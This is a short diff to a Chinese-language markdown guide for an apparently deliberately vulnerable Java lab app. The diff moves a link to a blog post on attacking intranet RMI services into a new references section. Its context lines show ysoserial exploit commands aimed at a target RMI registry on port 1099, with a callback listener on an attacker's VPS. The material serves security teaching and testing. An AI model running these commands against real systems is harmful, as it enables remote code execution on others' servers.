@@ -4,8 +4,6 @@
 
 用Idea启动该应用默认会在1099开RMI服务，所以可以直接测试。如果没有开RMI，可以在`org.joychou.RMI.Server`类运行main函数开启。
 
-具体利用方式可以参考[一次攻击内网rmi服务的深思](http://www.codersec.net/2018/09/%E4%B8%80%E6%AC%A1%E6%94%BB%E5%87%BB%E5%86%85%E7%BD%91rmi%E6%9C%8D%E5%8A%A1%E7%9A%84%E6%B7%B1%E6%80%9D/)这篇文章。
-
 ### 利用
 
 Java 1.8.121版本以下：
@@ -196,3 +194,7 @@ java -cp ysoserial-0.0.6-SNAPSHOall.jar ysoserial.exploit.JRMPListener 12345 Com
 ```
 java -cp ysoserial.jar ysoserial.exploit.RMIRegistryExploit2 target_ip 1099 vps_ip 12345
 ```
+
+### 参考
+
+- [一次攻击内网rmi服务的深思](http://www.codersec.net/2018/09/%E4%B8%80%E6%AC%A1%E6%94%BB%E5%87%BB%E5%86%85%E7%BD%91rmi%E6%9C%8D%E5%8A%A1%E7%9A%84%E6%B7%B1%E6%80%9D/)这篇文章。
